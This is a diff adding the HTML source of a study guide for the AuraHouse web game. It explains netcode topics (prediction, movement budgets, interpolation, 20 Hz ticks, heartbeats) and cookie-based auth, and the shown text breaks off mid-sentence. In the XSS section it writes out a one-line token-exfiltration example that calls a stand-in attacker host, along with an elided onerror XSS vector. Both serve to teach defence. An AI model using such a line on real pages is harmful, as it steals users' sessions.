@@ -1,0 +1,871 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>AuraHouse · Phase 1 quiz, explained</title>
+<!-- Source of docs/guide/phase-1-quiz-explained.pdf. To rebuild the PDF:
+     brave-browser --headless --disable-gpu --no-pdf-header-footer \
+       --print-to-pdf=docs/guide/phase-1-quiz-explained.pdf docs/guide/phase-1-quiz-explained.html -->
+<style>
+  @page { size: A4; margin: 18mm 16mm 18mm 16mm; }
+  :root { --ink: #1d2230; --muted: #5b6374; --line: #d9dde5; --accent: #3d5a98; --code-bg: #f4f5f8; --good: #2f7a4b; --bad: #a33b3b; }
+  * { box-sizing: border-box; }
+  body { font: 10.5pt/1.5 "Inter", "Segoe UI", system-ui, sans-serif; color: var(--ink); margin: 0; }
+  h1 { font-size: 26pt; margin: 0 0 4pt; letter-spacing: -0.5pt; }
+  h2 { font-size: 16pt; margin: 0 0 8pt; padding-bottom: 4pt; border-bottom: 2px solid var(--accent); color: var(--accent); }
+  h3 { font-size: 11.5pt; margin: 14pt 0 4pt; }
+  h3 code { font-size: 10.5pt; background: none; padding: 0; }
+  p { margin: 0 0 7pt; }
+  ul, ol { margin: 0 0 7pt; padding-left: 18pt; }
+  li { margin-bottom: 2pt; }
+  code { font: 9pt/1.4 "JetBrains Mono", "DejaVu Sans Mono", monospace; background: var(--code-bg); padding: 0 2pt; border-radius: 2pt; }
+  pre { font: 8.3pt/1.42 "JetBrains Mono", "DejaVu Sans Mono", monospace; background: var(--code-bg); border-left: 3px solid var(--accent);
+        padding: 6pt 8pt; margin: 4pt 0 8pt; white-space: pre-wrap; break-inside: avoid; }
+  pre code { background: none; padding: 0; font: inherit; }
+  section { margin-top: 22pt; }
+  section.cover, section.newpage { break-before: page; margin-top: 0; }
+  section.cover { break-before: auto; }
+  h2 { break-after: avoid; } h3 { break-after: avoid; }
+  .lede { color: var(--muted); font-size: 12pt; margin-bottom: 14pt; }
+  .box { border: 1px solid var(--line); border-radius: 4pt; padding: 7pt 10pt; margin: 8pt 0; break-inside: avoid; background: #fafbfc; }
+  .box strong:first-child { color: var(--accent); }
+  .q { font-size: 11pt; font-style: italic; color: var(--muted); margin-bottom: 8pt; }
+  .answer { border-left: 4px solid var(--good); background: #f3f9f5; padding: 7pt 10pt; margin: 6pt 0 10pt; break-inside: avoid; }
+  .answer strong:first-child { color: var(--good); }
+  .break { border-left: 4px solid var(--bad); background: #fbf4f4; padding: 7pt 10pt; margin: 8pt 0; break-inside: avoid; }
+  .break strong:first-child { color: var(--bad); }
+  .where { font-size: 9.5pt; color: var(--muted); }
+  table { border-collapse: collapse; width: 100%; margin: 6pt 0 10pt; font-size: 9.5pt; break-inside: avoid; }
+  th, td { text-align: left; vertical-align: top; padding: 4pt 6pt; border-bottom: 1px solid var(--line); }
+  th { background: var(--code-bg); }
+  .toc li { margin-bottom: 3pt; }
+  svg { display: block; margin: 6pt auto 10pt; break-inside: avoid; }
+  svg text { font-family: "Inter", "Segoe UI", system-ui, sans-serif; }
+  .muted { color: var(--muted); }
+</style>
+</head>
+<body>
+
+<section class="cover">
+  <h1>AuraHouse</h1>
+  <p class="lede">Phase 1 quiz, explained · how movement, auth and connections really work<br>
+  <span class="muted">Written 2026-12-09, at the end of Phase 1 task 10</span></p>
+
+  <p>At the end of task 10 you got ten questions. This guide answers each one, then keeps
+  going: what the problem is underneath, how the AuraHouse code solves it (with the real
+  code and where to find it), what would break without it, and what bigger games do.</p>
+
+  <h3>Contents</h3>
+  <p><strong>Movement and netcode</strong></p>
+  <ol class="toc">
+    <li>Your avatar moves before the server agrees: client-side prediction</li>
+    <li>Why a movement budget and not distance ÷ time</li>
+    <li>Why others are drawn 100 ms in the past: interpolation</li>
+    <li>Why a fixed 20 Hz tick instead of forwarding every message</li>
+    <li>Why a sleeping laptop left a ghost, and how the heartbeat fixes it</li>
+  </ol>
+  <p><strong>Auth and connections</strong></p>
+  <ol class="toc" start="6">
+    <li>Why the login token is in an httpOnly cookie</li>
+    <li>How <code>/rt</code> knows who you are</li>
+    <li>How the client tells "logged out" from "server down"</li>
+    <li>Why a replaced tab does not reconnect by itself</li>
+    <li>Why restored positions are keyed by user id, and chosen by the server</li>
+  </ol>
+  <p>Last page: <strong>one reconnect, end to end</strong>, which ties most of the answers together.</p>
+
+  <div class="box"><strong>How to read this.</strong> Each chapter starts with the question,
+  then a short <span style="color:var(--good)"><strong>answer</strong></span> you could give
+  in an interview. Everything after it is the "rabbit hole". Paths are relative to the repo
+  root, and <code>file.ts:123</code> means line 123 at the time of writing. Code excerpts
+  are trimmed copies of the real files.</div>
+
+  <div class="box"><strong>Three words used everywhere.</strong>
+  <em>Pose</em> = where an avatar stands plus which way it faces
+  (<code>{ position: {x,y,z}, rotation }</code>). <em>Room</em> = one Space held in the
+  server's memory, with everyone currently inside it. <em>Connection</em> (or member) = one
+  open WebSocket. One user can have several over time, and each gets a new random id.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>1 · Your avatar moves before the server agrees</h2>
+  <p class="q">When you press W, your avatar moves at once, before the server has seen
+  anything. What is this technique called, and what does the server do if it disagrees
+  with where you went?</p>
+
+  <div class="answer"><strong>Answer.</strong> <em>Client-side prediction.</em> The client
+  doesn't wait for permission. It moves your avatar straight away and tells the server
+  afterwards (<code>movement:update</code>, about 15 times a second). The server checks
+  each reported pose. If it is impossible (outside the Space, or too fast), the server
+  keeps your old pose and sends <code>movement:correct</code> with where it thinks you
+  are, and the client snaps back there.</div>
+
+  <h3>The problem underneath: the speed of light is too slow</h3>
+  <p>A message from your browser to a server and back (a <em>round trip</em>) takes time:
+  around 1 ms on your own computer, 20–80 ms in the same country, 150–300 ms across the
+  world. If your avatar only moved after the server said "OK", every key press would
+  feel sticky. At 60 frames per second one frame is 16.7 ms, so a 100 ms round trip means
+  you press W and see nothing for six frames. Players notice anything above roughly 50 ms.</p>
+  <p>So the client <em>predicts</em>: it assumes the server will agree, because the client
+  follows the same rules. If the rules are the same on both sides, an honest client is
+  never wrong, and the server's check is just a safety net.</p>
+
+  <h3>How AuraHouse does it</h3>
+  <p>Every frame, <code>LocalPlayer</code> in
+  <code>apps/client/src/features/movement/MovementScene.tsx</code> does the whole walk
+  itself: keys → direction relative to the camera → <code>speed × dt</code> → clamp to the
+  floor → face that way. Then, about 15 times a second, it reports the result:</p>
+<pre><code>// MovementScene.tsx:212 (trimmed)
+s.sendTimer += delta;
+if (s.sendTimer &gt;= SEND_INTERVAL) {          // 1 / MOVE_SEND_RATE_HZ = 1/15 s
+  s.sendTimer %= SEND_INTERVAL;
+  const moved  = p.distanceTo(s.lastSentPosition) &gt; SEND_MIN_DISTANCE;
+  const turned = Math.abs(wrapAngle(s.facing - s.lastSentFacing)) &gt; SEND_MIN_TURN;
+  if (moved || turned) {
+    if (send({ type: "movement:update", position: {...}, rotation: s.facing })) {
+      s.lastSentPosition.copy(p);  s.lastSentFacing = s.facing;
+    }
+  }
+}</code></pre>
+  <p>Standing still sends nothing. That's the "only when it moved" rule from CLAUDE.md.</p>
+  <p><strong>The rules are shared, not copied.</strong> <code>WALK_SPEED</code>,
+  <code>RUN_SPEED</code>, <code>AVATAR_RADIUS</code> and the <code>walkableBounds()</code>
+  helper live in <code>packages/protocol/src/movement.ts</code>, and both the client and
+  the server import them. If someone changed the walk speed only on the client, honest
+  players would start getting corrected. Sharing one file makes that mistake impossible.</p>
+
+  <h3>The correction path</h3>
+  <p>The server (<code>apps/server/src/features/movement/index.ts</code>) checks every
+  update. It must be in a Room, inside <code>walkableBounds</code>, and within the movement
+  budget (chapter 2). A failed check answers only that client:</p>
+<pre><code>// server movement/index.ts
+function correct(conn, pose, reason) {
+  conn.send({ type: "movement:correct", ...pose, reason });   // reason: out_of_bounds | too_fast
+}</code></pre>
+  <p>On the client, <code>onMessage</code> doesn't touch the avatar directly. It drops the
+  pose into a one-slot <em>mailbox</em> (<code>corrections.ts</code>), and the frame loop
+  picks it up on the next frame (<code>MovementScene.tsx:131</code>). It teleports the avatar
+  there, jumps the camera too, and sets <code>lastSentPosition</code> to the corrected spot,
+  so the client doesn't immediately report the pose the server just gave it.</p>
+  <p>Why a mailbox? Messages arrive outside React's render loop, while the avatar's position
+  lives in a ref that only the frame loop touches. With a mailbox, exactly one place
+  changes the position, and no React re-render is needed.</p>
+
+  <h3>Deeper: what big games add</h3>
+  <ul>
+    <li><strong>Reconciliation with replay.</strong> Shooters number every input. When a
+    correction for input #120 arrives, the client snaps to it and then <em>re-applies</em>
+    inputs #121–#130 that the server hasn't answered yet, so the player barely notices.
+    AuraHouse doesn't need this: an honest client is never corrected, so a correction only
+    hits cheaters or bugs, and a hard snap is fine for them.</li>
+    <li><strong>Sending inputs instead of positions.</strong> Some games send "W is held"
+    and let the server run the movement. That's more secure, because the server computes
+    the position, but the server then has to simulate everyone's physics. AuraHouse sends
+    positions and <em>verifies</em> them ("trust but verify"). That's simpler, and it stays
+    fair as long as the checks are tight.</li>
+  </ul>
+  <div class="break"><strong>Watch out in Phase 4.</strong> Today the only obstacle is the
+  edge of the floor. When voxel walls exist, a cheating client could report a pose on the
+  other side of a thin wall, within its budget. The server check will then need a
+  collision test too, not just bounds and speed.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>2 · A movement budget, not distance ÷ time</h2>
+  <p class="q">The server checks speed with a movement budget instead of "distance ÷ time
+  between two messages". What goes wrong with distance ÷ time on a real network?</p>
+
+  <div class="answer"><strong>Answer.</strong> Messages don't arrive as evenly spaced as
+  they were sent. Network <em>jitter</em> (a short hiccup, then everything at once) can
+  bring two updates sent 67 ms apart within 1 ms of each other. Distance ÷ time then
+  computes an impossible speed and punishes an honest player. A budget measures how far you
+  moved <em>in total</em> against how much time has passed, so bunched messages are fine,
+  but you still can't go faster than the limit for more than a moment.</div>
+
+  <h3>The jitter example, with real numbers</h3>
+  <p>You run (7 m/s) and the client sends every 1/15 s ≈ 67 ms, so each update moves you
+  7 × 0.067 ≈ 0.47 m. Normally they arrive about 67 ms apart. Now Wi-Fi stalls for 200 ms,
+  and three updates sit in a buffer, then arrive together:</p>
+  <table>
+    <tr><th>Update</th><th>Sent at</th><th>Arrives at</th><th>Distance</th><th>Distance ÷ arrival gap</th></tr>
+    <tr><td>#1</td><td>0 ms</td><td>200 ms</td><td>0.47 m</td><td>(first)</td></tr>
+    <tr><td>#2</td><td>67 ms</td><td>201 ms</td><td>0.47 m</td><td>0.47 / 0.001 s = <strong>470 m/s</strong> ✗</td></tr>
+    <tr><td>#3</td><td>133 ms</td><td>202 ms</td><td>0.47 m</td><td><strong>470 m/s</strong> ✗</td></tr>
+  </table>
+  <p>An honest player would be snapped back twice. You can't fix this by using the
+  <em>client's</em> send times instead, because the client could simply lie about them.
+  The server must use only its own clock.</p>
+
+  <h3>The budget: a "token bucket"</h3>
+  <p>This is a classic algorithm called a <em>token bucket</em>, also used for API rate
+  limits. Think of a phone's data allowance that tops itself up:</p>
+  <ul>
+    <li>The bucket holds <em>meters</em>. It refills at <code>MAX_SPEED</code> meters per
+    second, measured with the <strong>server's</strong> clock.</li>
+    <li>It can't hold more than <code>MAX_BUDGET</code>, so you can't save up forever.</li>
+    <li>Every accepted move spends its length. A move longer than what's in the bucket is
+    refused as <code>too_fast</code>.</li>
+  </ul>
+<pre><code>// server movement/index.ts
+const MAX_SPEED  = RUN_SPEED * MOVE_SPEED_TOLERANCE;      // 7 × 1.25 = 8.75 m/s
+const MAX_BUDGET = MAX_SPEED * MOVE_MAX_BURST_SECONDS;    // 8.75 × 0.5 = 4.375 m
+
+function refill(budget) {                                 // :76
+  const now = Date.now();
+  const seconds = (now - budget.refilledAt) / 1000;
+  budget.meters = Math.min(MAX_BUDGET, budget.meters + seconds * MAX_SPEED);
+  budget.refilledAt = now;
+}
+// in movement:update (:123)
+refill(budget);
+const meters = distance(current.position, next.position);
+if (meters &gt; budget.meters) return correct(conn, current, "too_fast");
+budget.meters -= meters;</code></pre>
+  <p>Replay the jitter example. The bucket started full (4.375 m). In 200 ms it gained
+  1.75 m but is capped at 4.375 m. The three updates spend 0.47 m each, 1.41 m in total, and
+  all three are accepted. The budget doesn't care <em>when</em> they arrived, only that the
+  total stays possible.</p>
+
+  <h3>Why the two "extra" numbers</h3>
+  <ul>
+    <li><strong><code>MOVE_SPEED_TOLERANCE = 1.25</code></strong> (25% headroom). Frame
+    times aren't exact, <code>setTimeout</code> fires late, and the client caps a slow frame
+    at 0.1 s. Small rounding adds up. Without headroom, an honest runner would sometimes
+    exceed exactly 7.000 m/s and be corrected.</li>
+    <li><strong><code>MOVE_MAX_BURST_SECONDS = 0.5</code></strong> (the bucket size). It's
+    big enough to absorb about half a second of bunched messages, and small enough that a
+    cheater can only "teleport" at most 4.375 m once, then is held to 8.75 m/s.</li>
+  </ul>
+  <p>Both live in <code>packages/protocol/src/movement.ts</code>, not in the server, so
+  they're documented next to the speeds they protect.</p>
+
+  <h3>Lifecycle of a budget</h3>
+  <p>A budget belongs to a <em>connection</em> (<code>budgets</code> map, keyed by
+  connection id). <code>room:join</code> gives a full one, and <code>room:leave</code>
+  deletes it. Since task 10, a returning user can be restored to a far-away pose. They still
+  get a full budget, which is fine because the restore sets the server's pose directly and
+  doesn't spend any meters.</p>
+  <div class="box"><strong>Same idea, different place.</strong> Chat's rate limit
+  (<code>CHAT_RATE_MAX_MESSAGES</code> per <code>CHAT_RATE_WINDOW_SECONDS</code>) solves
+  the same kind of problem, "not too much, too fast", for chat lines instead of meters.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>3 · Others are drawn 100 ms in the past</h2>
+  <p class="q">Why are other players drawn about 100 ms in the past instead of at the
+  newest position received?</p>
+
+  <div class="answer"><strong>Answer.</strong> Snapshots arrive only every 50 ms at best,
+  and unevenly. Drawing each one the moment it arrives looks like a jerky slideshow. If you
+  draw the world slightly in the past, you almost always already hold one snapshot from just
+  <em>before</em> that moment and one from just <em>after</em> it, so you can slide smoothly
+  between two known, true positions. That's <em>interpolation</em>. The price is that you
+  see others about 100 ms late, which nobody notices when walking.</div>
+
+  <h3>Three ways to show a remote player</h3>
+  <table>
+    <tr><th>Method</th><th>What you see</th><th>Problem</th></tr>
+    <tr><td><strong>Snap</strong> to each new pose</td><td>Moves 20 times a second while
+    your screen draws 60</td><td>Stutters, and worse with jitter</td></tr>
+    <tr><td><strong>Extrapolate</strong> (guess ahead from speed)</td><td>Smooth, and
+    "on time"</td><td>Wrong whenever they stop or turn: they overshoot, then get pulled
+    back</td></tr>
+    <tr><td><strong>Interpolate</strong> in the past</td><td>Smooth and always a real
+    position</td><td>Always a little late</td></tr>
+  </table>
+  <p>AuraHouse interpolates.</p>
+
+  <svg width="620" height="150" viewBox="0 0 620 150">
+    <line x1="20" y1="70" x2="600" y2="70" stroke="#5b6374" stroke-width="1.5"/>
+    <text x="600" y="92" font-size="10" text-anchor="end" fill="#5b6374">server time →</text>
+    <g fill="#3d5a98">
+      <circle cx="80" cy="70" r="6"/><circle cx="180" cy="70" r="6"/><circle cx="280" cy="70" r="6"/>
+      <circle cx="380" cy="70" r="6"/><circle cx="480" cy="70" r="6"/>
+    </g>
+    <g font-size="9.5" fill="#3d5a98" text-anchor="middle">
+      <text x="80" y="58">snapshot</text><text x="180" y="58">snapshot</text><text x="280" y="58">A</text>
+      <text x="380" y="58">B</text><text x="480" y="58">newest</text>
+    </g>
+    <line x1="320" y1="25" x2="320" y2="115" stroke="#2f7a4b" stroke-width="2"/>
+    <text x="320" y="18" font-size="10" text-anchor="middle" fill="#2f7a4b">render time (we draw this moment)</text>
+    <line x1="520" y1="25" x2="520" y2="115" stroke="#a33b3b" stroke-width="2"/>
+    <text x="520" y="18" font-size="10" text-anchor="middle" fill="#a33b3b">now</text>
+    <line x1="320" y1="125" x2="520" y2="125" stroke="#5b6374" marker-end="url(#a)" marker-start="url(#a)"/>
+    <text x="420" y="142" font-size="10" text-anchor="middle" fill="#5b6374">INTERPOLATION_DELAY_MS = 100 ms (two ticks)</text>
+    <text x="330" y="105" font-size="9.5" fill="#2f7a4b">between A and B: 40% of the way</text>
+    <defs><marker id="a" viewBox="0 0 10 10" refX="5" refY="5" markerWidth="6" markerHeight="6" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z" fill="#5b6374"/></marker></defs>
+  </svg>
+
+  <h3>How AuraHouse does it (<code>apps/client/src/features/movement/remotes.ts</code>)</h3>
+  <ol>
+    <li><strong>Buffer.</strong> <code>applySnapshot</code> (:44) appends each player's
+    pose, stamped with the snapshot's server <code>time</code>, to that player's list.</li>
+    <li><strong>Pick a moment.</strong> <code>remoteRenderTime()</code> (:94) =
+    <code>Date.now() − clockOffset − 100</code>, meaning "now, in server time, minus 100 ms".</li>
+    <li><strong>Blend.</strong> Every frame, <code>sampleRemote</code> (:103) finds the two
+    samples A and B around that moment and mixes them:
+    <code>k = (time − A.t) / (B.t − A.t)</code>, position = <code>lerp(A, B, k)</code>,
+    turning the short way round with <code>turnTowards</code>. Samples older than A are
+    thrown away.</li>
+  </ol>
+<pre><code>// remotes.ts, sampleRemote (trimmed)
+while (buffer.length &gt;= 2 &amp;&amp; buffer[1].t &lt;= time) buffer.shift();   // forget the past
+const a = buffer[0], b = buffer[1];
+if (!b || time &lt;= a.t) { hold a; }                                  // nothing newer: stand still
+const k = (time - a.t) / (b.t - a.t);                                // 0 = at a, 1 = at b
+write(out, lerp(pa.x, pb.x, k), ..., turnTowards(a.rot, b.rot, k));</code></pre>
+
+  <h3>Rabbit hole 1: two clocks</h3>
+  <p>Snapshot times are the <em>server's</em> <code>Date.now()</code>, while the browser has
+  its own clock, which can be seconds off. So the client estimates
+  <code>clockOffset = myClock − serverTime</code> from every snapshot. That difference also
+  contains the network delay, which is fine, since we only need a consistent offset. Each new
+  measurement only moves the estimate by 10% (<code>CLOCK_OFFSET_SMOOTHING = 0.1</code>, an
+  "exponential moving average"), so one late snapshot doesn't make everyone jump.</p>
+
+  <h3>Rabbit hole 2: the "they stood still" trick</h3>
+  <p>The server only sends players who <em>changed</em> (chapter 4). Suppose someone stands
+  still for 10 seconds, then steps forward. The buffer holds a sample from 10 s ago and one
+  from now, and blending between those spreads the step over 10 s, which really means it
+  pops instantly. So when the gap is longer than 1.5 ticks (<code>IDLE_GAP_TICKS</code>,
+  :65), <code>applySnapshot</code> first inserts "they were still at the old pose one tick
+  ago". The walk then starts from there, smoothly.</p>
+
+  <h3>Why exactly 100 ms?</h3>
+  <p>Snapshots come every 50 ms (20 Hz), so a 100 ms delay covers two ticks. If one snapshot
+  is late or merged with the next, the client still has a sample after the render time.
+  With only 50 ms, a single late packet would leave nothing to blend towards, and the
+  avatar would freeze for a moment.</p>
+  <div class="box"><strong>Deeper: lag compensation.</strong> In a shooter, "you see the
+  enemy 100 ms late" matters: you aim at where they <em>were</em>. Those servers keep a
+  history and rewind everyone to what the shooter saw before checking the hit. AuraHouse
+  has nothing to aim at, so it doesn't need that. ADR 0010 notes it as a v2 concern.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>4 · A fixed 20 Hz tick</h2>
+  <p class="q">The server sends snapshots on a fixed 20 Hz tick instead of forwarding each
+  <code>movement:update</code> the moment it arrives. Give one advantage.</p>
+
+  <div class="answer"><strong>Answer.</strong> Traffic stays small and predictable.
+  Forwarding means every update from every player goes to every other player, which grows
+  with the <em>square</em> of the number of players. With a tick, each player gets at most
+  20 messages a second, each with all the changes batched together, however many people
+  move. Bonus: the snapshots are evenly spaced and time-stamped, which is exactly what
+  interpolation (chapter 3) wants.</div>
+
+  <h3>The arithmetic</h3>
+  <p>Say N players are all walking, each sending 15 updates a second.</p>
+  <table>
+    <tr><th></th><th>Forward each update</th><th>20 Hz tick</th></tr>
+    <tr><td>Formula (messages sent per second)</td><td>N × (N−1) × 15</td><td>N × 20</td></tr>
+    <tr><td>N = 2</td><td>30</td><td>40</td></tr>
+    <tr><td>N = 10</td><td>1,350</td><td>200</td></tr>
+    <tr><td>N = 50</td><td><strong>36,750</strong></td><td><strong>1,000</strong></td></tr>
+  </table>
+  <p>Every message has a fixed cost on top of its content: a WebSocket frame header, a
+  <code>JSON.stringify</code>, and a system call to the network. Batching 49 poses into one
+  message pays that cost once instead of 49 times.</p>
+
+  <h3>How AuraHouse does it</h3>
+  <p>Core owns the clock, and features own the content:</p>
+<pre><code>// apps/server/src/core/room.ts:189
+ticker = setInterval(() =&gt; tick(log), 1000 / SERVER_TICK_RATE_HZ);   // 20 Hz → every 50 ms
+// tick(): for every Room with people in it, run each feature's hooks["room:tick"](room)</code></pre>
+  <p>The movement feature keeps two notes between ticks: <code>changed</code> (connection ids
+  that moved) and <code>left</code> (per Room, ids that left). Its <code>room:tick</code>
+  hook (<code>movement/index.ts:194</code>) then works like this:</p>
+  <ol>
+    <li>Collect the changed members of this Room, removing them from <code>changed</code> as it goes.</li>
+    <li>For each member, send <em>one</em> <code>movement:snapshot</code> with everyone
+    else's changes plus who left, leaving out the member's own pose (it already knows where
+    it is).</li>
+    <li>If nobody changed and nobody left, send nothing. A quiet Room costs zero traffic.</li>
+  </ol>
+  <p>This is also why Rule 2 holds: <code>room.ts</code> never mentions movement. It just
+  calls whatever <code>room:tick</code> hooks are registered. Remove movement from the
+  registry and the tick runs with one hook fewer.</p>
+
+  <h3>Choosing the numbers</h3>
+  <ul>
+    <li><strong>Tick 20 Hz, client send 15 Hz.</strong> The tick is a bit faster than the
+    send rate, so updates don't wait long. Minecraft's server also runs at 20 ticks a second,
+    while fast shooters run at 64–128 Hz, paying with much more bandwidth and CPU.</li>
+    <li>All of these live in shared constants (<code>SERVER_TICK_RATE_HZ</code> in
+    <code>packages/protocol/src/rt.ts</code>, <code>MOVE_SEND_RATE_HZ</code> and
+    <code>INTERPOLATION_DELAY_MS</code> in <code>movement.ts</code>), never as magic numbers,
+    which is a CLAUDE.md rule.</li>
+  </ul>
+  <div class="box"><strong>Small fix from task 10.</strong> <code>room:tick</code> skips
+  empty Rooms. When the last person left a Room, their id stayed in <code>left</code>
+  forever, and the next visitor received a stale "left" list. Now
+  <code>room:leave</code> clears the list when the Room becomes empty.</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>5 · Ghosts, and the heartbeat</h2>
+  <p class="q">Before task 10, a laptop that went to sleep left a frozen "ghost" avatar for
+  minutes, but a closed tab didn't. Why the difference, and how does the heartbeat fix it?</p>
+
+  <div class="answer"><strong>Answer.</strong> Closing a tab is a <em>polite</em> goodbye:
+  the browser sends a WebSocket close frame and the operating system closes the TCP
+  connection, so the server's <code>close</code> event fires at once and the avatar is
+  removed. A sleeping laptop just goes <em>silent</em>, and TCP has no way to tell "silent"
+  from "dead" until it tries to send something. The heartbeat makes the server ask every
+  10 s ("ping"). Browsers answer automatically ("pong"). A connection that missed the
+  previous answer is cut, and the normal leave cleanup removes the avatar within 10–20 s.</div>
+
+  <h3>The rabbit hole: a TCP "connection" is just two notes</h3>
+  <p>There is no wire or permanent line between your browser and the server. A TCP
+  connection is a note in each computer's memory: "I'm talking to that address and port,
+  and here's where we got to". Packets only flow when someone has something to send. If
+  your laptop sleeps, it sends nothing, and the server's note still says "connected".</p>
+  <ul>
+    <li>The server only discovers the truth when it <em>sends</em> something and gets no
+    acknowledgment. Linux then retries with growing pauses for around <strong>15
+    minutes</strong> before giving up.</li>
+    <li>Worse, in a quiet Room the server may never send anything to that connection,
+    because snapshots only carry changes. The ghost could stay indefinitely.</li>
+  </ul>
+
+  <h3>WebSocket ping and pong</h3>
+  <p>The WebSocket protocol has <em>control frames</em> next to normal messages: a ping
+  (opcode 0x9) and a pong (opcode 0xA). A browser must answer every ping with a pong by
+  itself. Your page code never sees either, and that's why the client needed no change.</p>
+<pre><code>// apps/server/src/core/realtime.ts:81 (trimmed)
+const heartbeats = new Map&lt;WebSocket, { answered: boolean; log }&gt;();
+const heartbeatTimer = setInterval(() =&gt; {
+  for (const [ws, beat] of heartbeats) {
+    if (!beat.answered) {                       // silent since the last round?
+      beat.log.info("realtime: no pong, terminating");
+      ws.terminate();                           // cut now; "close" runs the normal cleanup
+      continue;
+    }
+    beat.answered = false;                      // mark "waiting"...
+    if (ws.readyState === ws.OPEN) ws.ping();   // ...and ask again
+  }
+}, ctx.config.RT_HEARTBEAT_SECONDS * 1000);
+
+// per connection (:168)
+heartbeats.set(ws, beat);
+ws.on("pong", () =&gt; { beat.answered = true; });</code></pre>
+
+  <h3>Why "10 to 20 seconds"?</h3>
+  <p>The laptop might fall asleep right <em>after</em> answering a ping. Round 1 (10 s later)
+  sends a ping and marks it waiting. Round 2 (20 s) sees no answer and cuts it. If it fell
+  asleep just <em>before</em> a ping, the next round already cuts it. So the worst case is
+  two intervals and the best case one.</p>
+
+  <h3>Why <code>terminate()</code> and not <code>close()</code>?</h3>
+  <p><code>close()</code> is the polite version: it sends a close frame and waits for the
+  other side to answer, which a dead laptop never does. <code>terminate()</code> destroys
+  the socket immediately.</p>
+
+  <h3>From "cut" to "gone from everyone's screen"</h3>
+  <ol>
+    <li><code>ws.terminate()</code> → the socket's <code>close</code> event fires.</li>
+    <li><code>realtime.ts</code> removes it from <code>heartbeats</code> and calls
+    <code>ctx.rooms.leaveAll(conn)</code>.</li>
+    <li><code>room.leave</code> runs every feature's <code>room:leave</code> hook: presence
+    broadcasts <code>presence:leave</code>, and movement adds the id to <code>left</code>.</li>
+    <li>On the next tick (≤ 50 ms), everyone's snapshot carries <code>left: [id]</code>.
+    <code>applySnapshot</code> deletes that player's buffer and removes them from
+    <code>useRemoteStore</code>, so React unmounts the avatar. The looks store drops their
+    name too.</li>
+  </ol>
+  <p>The heartbeat added no feature code. It reuses the cleanup path that a closed tab
+  already used. That's the payoff of keeping "leaving" in one place.</p>
+  <div class="break"><strong>Known limit.</strong> It only works one way. The server notices
+  a dead client, but a client whose <em>server</em> went silent can't tell, because browsers
+  hide ping frames from page code. It would just see a quiet Room. If that becomes a real
+  problem, we'd add an app-level <code>rt:ping</code> message (ADR 0010).</div>
+</section>
+
+<!-- ============================================================ -->
+<section class="newpage">
+  <h2>6 · The token lives in an httpOnly cookie</h2>
+  <p class="q">The login token is in an httpOnly cookie, not in <code>localStorage</code>.
+  What attack does that protect against?</p>
+
+  <div class="answer"><strong>Answer.</strong> <em>Cross-site scripting (XSS)</em>, meaning
+  someone else's JavaScript running inside our page. Anything in <code>localStorage</code>
+  can be read by any script on the page with one line, sent to the attacker, and used from
+  their own computer until it expires. An <code>httpOnly</code> cookie is invisible to
+  JavaScript (<code>document.cookie</code> doesn't show it). The browser attaches it to
+  requests by itself, so the token can't be <em>stolen</em>.</div>
+
+  <h3>How someone else's script gets into your page</h3>
+  <ul>
+    <li>A bug renders user text as HTML. Imagine chat showing messages with
+    <code>dangerouslySetInnerHTML</code>, and someone sends
+    <code>&lt;img src=x onerror="..."&gt;</code>. React prints text safely by default,
+    which is why chat uses plain <code>{text}</code>.</li>
+    <li>A compromised npm package, which runs with full access to the page.</li>
+    <li>A browser extension, or a third-party script added later.</li>
+  </ul>
+  <p>With <code>localStorage</code> the attack is one line:
+  <code>fetch("https://evil.example/?t=" + localStorage.getItem("token"))</code>. The
+  attacker now holds your login on their own computer.</p>
+  <p>With <code>httpOnly</code> they can still misuse your session <em>while your tab is
+  open</em>, because their script's requests carry your cookie. But they can't take it away
+  and keep using it. So httpOnly limits the damage; it doesn't replace avoiding XSS bugs.</p>
+
+  <h3>The cookie, flag by flag (<code>apps/server/src/core/auth.ts:45</code>)</h3>
+<pre><code>const cookieOptions = {
+  httpOnly: true,               // page JavaScript can't read it, so an XSS bug can't steal it
+  sameSite: "lax",              // not sent with requests other sites trigger (CSRF protection)
+  secure: config.COOKIE_SECURE, // HTTPS only, in production
+  path: "/",
+} as const;
+reply.setCookie(SESSION_COOKIE, token, { ...cookieOptions, maxAge: ttlSeconds });  // 7 days</code></pre>
+  <ul>
+    <li><strong>The new risk cookies bring: CSRF.</strong> Browsers attach cookies
+    automatically, so a page on <em>another</em> site could make your browser send a request
+    to AuraHouse, and the cookie would ride along. That's <em>cross-site request forgery</em>.
+    <code>SameSite=Lax</code> tells the browser not to attach the cookie to requests started
+    by other sites (form posts, <code>fetch</code>, WebSockets). Only clicking a plain link
+    to us brings it along.</li>
+    <li><strong>Secure.</strong> Never send the cookie over plain HTTP, where anyone on the
+    same café Wi-Fi could read it. It's off in development (<code>http://localhost</code>)
+    and must be on in production.</li>
+  </ul>
+
+  <h3>What is inside the token?</h3>
+  <p>A JWT has three parts separated by dots: a header, a payload, and a signature. The
+  payload is only base64-encoded, not encrypted, so anyone who has the token can read
+  <code>{ sub: "&lt;user id&gt;", iat, exp }</code>. It is <em>signed</em> with
+  <code>JWT_SECRET</code> using HS256. Change a single character and
+  <code>jwtVerify</code> rejects it, and nobody can produce a valid signature without the
+  secret. That's why the server can trust the user id inside without a database lookup,
+  and why the secret has no default and must be long.</p>
+
+  <h3>Around it</h3>
+  <ul>
+    <li><strong>Passwords</strong> are hashed with bcrypt at cost 12
+    (<code>BCRYPT_ROUNDS</code>), which is slow on purpose: each +1 doubles the work for
+    attackers too.</li>
+    <li>Login answers the same <code>401 invalid email or password</code> for an unknown
+    email and a wrong password, and even compares against a dummy hash
+    (<code>features/auth/index.ts:90</code>) so the response time doesn't reveal which
+    emails exist.</li>
+    <li>Never log passwords, hashes or tokens (CLAUDE.md). The ghost test script from task 10
+    keeps only <code>name=value</code> of the cookie and never prints it.</li>
+  </ul>
+  <div class="break"><strong>Accepted weakness (ADR 0009).</strong> There is one token and
+  no refresh token. Logout deletes the cookie in <em>your</em> browser, but a copy someone
